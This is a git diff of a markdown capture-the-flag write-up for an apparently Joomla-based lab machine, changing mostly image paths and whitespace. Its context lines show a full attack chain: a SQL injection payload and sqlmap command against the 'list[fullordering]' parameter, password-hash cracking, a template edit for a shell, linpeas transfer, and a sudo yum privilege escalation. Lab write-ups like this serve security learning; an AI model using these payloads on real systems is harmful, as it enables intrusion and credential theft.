@@ -30,7 +30,7 @@ Service detection performed. Please report any incorrect results at https://nmap
 Nmap done: 1 IP address (1 host up) scanned in 60.65 seconds
 ```
 
-- doing directory busting didn’t give any good result
+* doing directory busting didn’t give any good result
 
 cmseek :
 
@@ -64,7 +64,7 @@ finding the joomla cms version
                         
 ```
 
-the version is `X.X.X` we check for known vulnerabilities for the cms with that version 
+the version is `X.X.X` we check for known vulnerabilities for the cms with that version
 
 searchsploit :
 
@@ -92,17 +92,17 @@ php/remote/44227.php :
 
 The Exploit-DB exploit (`44227.php`) is a web-based PHP exploit rather than a command-line script. Running it with `php 44227.php` only executes the PHP file directly and prints its HTML output to the terminal. Since the exploit uses an HTML form and expects HTTP requests, I hosted it using PHP's built-in web server with `php -S 127.0.0.1:8000` and accessed it through a browser.
 
-![image.png](image.png)
+![image.png](<../../.gitbook/assets/image (4).png>)
 
-we have a field to enter out target 
+we have a field to enter out target
 
-![image.png](image%201.png)
+![image.png](<../../.gitbook/assets/image 1 (4).png>)
 
 we find administrator creds for joomla
 
 Manual Way :
 
-we read the other hit in searchsploit `php/webapps/42033.txt` 
+we read the other hit in searchsploit `php/webapps/42033.txt`
 
 ```markdown
 searchsploit -x php/webapps/42033.txt
@@ -138,7 +138,7 @@ Parameter: list[fullordering] (GET)
     Payload: option=com_fields&view=fields&layout=modal&list[fullordering]=(SELECT * FROM (SELECT(SLEEP(5)))GDiu)
 ```
 
-we see that we have to use 
+we see that we have to use
 
 ```markdown
 sqlmap -u "http://localhost/index.php?option=com_fields&view=fields&layout=modal&list[fullordering]=updatexml" --risk=3 --level=5 --random-agent --dbs -p "list[fullordering]"
@@ -534,7 +534,7 @@ Table: #__users
 [*] ending @ 14:22:11 /2026-08-24/
 ```
 
-we see the password is hash we identify the mode and crack it using hashcat 
+we see the password is hash we identify the mode and crack it using hashcat
 
 ```markdown
 └─# hashid -m 'Redacted'     
@@ -554,27 +554,27 @@ Redacted:Redacted
 
 we log in:
 
-![image.png](image%202.png)
+![image.png](<../../.gitbook/assets/image 2 (4).png>)
 
 we go to templates
 
-![image.png](image%203.png)
+![image.png](<../../.gitbook/assets/image 3 (4).png>)
 
 we go to protostar details and files
 
 we edit the `index.php` to :
 
-![image.png](image%204.png)
+![image.png](<../../.gitbook/assets/image 4 (4).png>)
 
-![image.png](image%205.png)
+![image.png](<../../.gitbook/assets/image 5 (3).png>)
 
 we click save then the button `template preview` :
 
-![image.png](image%206.png)
+![image.png](<../../.gitbook/assets/image 6 (3).png>)
 
 ## Shell as apache :
 
-![image.png](image%207.png)
+![image.png](<../../.gitbook/assets/image 7 (2).png>)
 
 we get `linpeas.sh` :
 
@@ -582,7 +582,7 @@ we get `linpeas.sh` :
 python3 -m http.server 1111
 ```
 
-![image.png](image%208.png)
+![image.png](<../../.gitbook/assets/image 8 (2).png>)
 
 from the apache shell :
 
@@ -606,7 +606,7 @@ chmod +x linpeas.sh
 
 we find some open password in php config file :
 
-![image.png](image%209.png)
+![image.png](<../../.gitbook/assets/image 9 (2).png>)
 
 we switch to the user `jjameson` with the password we found:
 
@@ -618,7 +618,7 @@ Password:
 
 we get the `user flag` :
 
-![image.png](image%2010.png)
+![image.png](<../../.gitbook/assets/image 10 (1).png>)
 
 ```markdown
 sudo -l
@@ -628,7 +628,7 @@ we see that we can run the binary yum with sudo prev with no password :
 
 we go to gtfo bins :
 
-![image.png](image%2011.png)
+![image.png](<../../.gitbook/assets/image 11 (1).png>)
 
 we run the cmds :
 
@@ -660,4 +660,4 @@ sudo yum -c $TF/x --enableplugin=y
 
 we get the `root flag` :
 
-![image.png](image%2012.png)
+![image.png](<../../.gitbook/assets/image 12 (1).png>)
